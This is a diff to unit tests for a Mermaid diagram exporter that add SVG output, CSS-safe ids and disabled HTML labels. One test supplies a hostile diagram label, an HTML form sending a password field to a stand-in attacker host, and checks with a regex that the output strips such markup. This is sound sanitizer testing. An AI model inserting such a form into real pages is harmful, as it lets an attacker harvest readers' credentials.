@@ -112,7 +112,7 @@ class Pipeline(unittest.TestCase):
         mermaid_export.render = self.real_render
         self.tmp.cleanup()
 
-    def fake_render(self, source, png, workdir):
+    def fake_render(self, source, png, workdir, svg_id=None):
         self.rendered.append(source)
         if self.fail_on is not None and self.fail_on in source:
             raise mermaid_export.ExportError("Parse error on line 2")
@@ -183,6 +183,7 @@ source = open(arg("-i")).read()
 with open(os.environ["FAKE_NPX_RECORD"], "a") as f:
     f.write(json.dumps({{
         "argv": a, "cwd": os.getcwd(), "config": json.load(open(arg("-p"))), "source": source,
+        "mermaid": json.load(open(arg("-c"))) if "-c" in a else None,
         "skip_download": os.environ.get("PUPPETEER_SKIP_DOWNLOAD"),
         "ignore_scripts": os.environ.get("npm_config_ignore_scripts"),
     }}) + "\\n")
@@ -247,9 +248,36 @@ class Invocation(unittest.TestCase):
         self.assertEqual(argv[argv.index("-b") + 1], "white")
         self.assertEqual(argv[argv.index("-s") + 1], "2")
         self.assertEqual(call["config"], {"executablePath": "/x/chrome"})
+        self.assertNotIn("--svgId", argv)
         self.assertEqual(call["source"], "A --> B\n")
         self.assertEqual(call["skip_download"], "1")
         self.assertTrue(is_png(out.strip()))
+
+    def test_svg_format_is_transparent_and_measured_in_a_font_every_reader_has(self):
+        code, out, err = self.export("```mermaid\nA\n```\n\n```mermaid\nB\n```\n", "--format", "svg")
+        self.assertEqual(code, 0, err)
+        self.assertEqual([os.path.basename(p) for p in out.split()], ["plan-diagram-1.svg", "plan-diagram-2.svg"])
+        calls = self.calls()
+        for call in calls:
+            argv = call["argv"]
+            self.assertEqual(argv[argv.index("-b") + 1], "transparent")
+            self.assertTrue(argv[argv.index("-o") + 1].endswith(".svg"))
+            self.assertTrue(call["mermaid"]["fontFamily"].startswith("Arial"))
+        # Inlined into one page, two diagrams sharing an id would share styles and arrowheads.
+        ids = [c["argv"][c["argv"].index("--svgId") + 1] for c in calls]
+        self.assertEqual(ids, ["mermaid-plan-diagram-1", "mermaid-plan-diagram-2"])
+        # Labels as HTML would let a label carry a form or an image into the page.
+        for call in calls:
+            self.assertIs(call["mermaid"]["htmlLabels"], False)
+
+    def test_an_svg_id_is_always_a_valid_css_name(self):
+        src = os.path.join(self.dir, "2 a.b.mmd")
+        with open(src, "w") as f:
+            f.write("A")
+        with contextlib.redirect_stdout(io.StringIO()):
+            self.assertEqual(mermaid_export.main([src, "--format", "svg"]), 0)
+        [call] = self.calls()
+        self.assertEqual(call["argv"][call["argv"].index("--svgId") + 1], "mermaid-2-a-b")
 
     def test_npx_runs_in_the_private_work_dir_with_install_scripts_off(self):
         self.export("```mermaid\nA\n```\n")
@@ -349,6 +377,18 @@ class Render(unittest.TestCase):
         self.assertEqual(r.stdout.split(), expected)
         self.assertTrue(all(is_png(p) for p in expected))
         self.assertEqual(sorted(os.listdir(outdir)), ["plan-diagram-1.png", "plan-diagram-2.png"])
+
+    def test_an_svg_carries_its_own_id_and_loads_nothing(self):
+        # "title" on its own is an id mermaid's sanitizer drops, and the styles with it.
+        hostile = GOOD + "\n  X[\"<form action='https://evil.example/'><input name='pw'/></form>\"]\n"
+        src = self.write("title.mmd", "%%{init: {'htmlLabels': true, 'flowchart': {'htmlLabels': true}}}%%\n" + hostile)
+        r = run(src, "--format", "svg")
+        self.assertEqual(r.returncode, 0, r.stderr)
+        with open(os.path.join(self.dir, "title.svg")) as f:
+            svg = f.read()
+        self.assertIn('id="mermaid-title"', svg[:300])
+        self.assertIn("Spool", svg)
+        self.assertNotRegex(svg, r"<script|<foreignObject|<form|<input|@import")
 
     def test_invalid_mermaid_fails_and_leaves_no_png(self):
         src = self.write("bad.mmd", "flowchart LR\n  A -->\n")
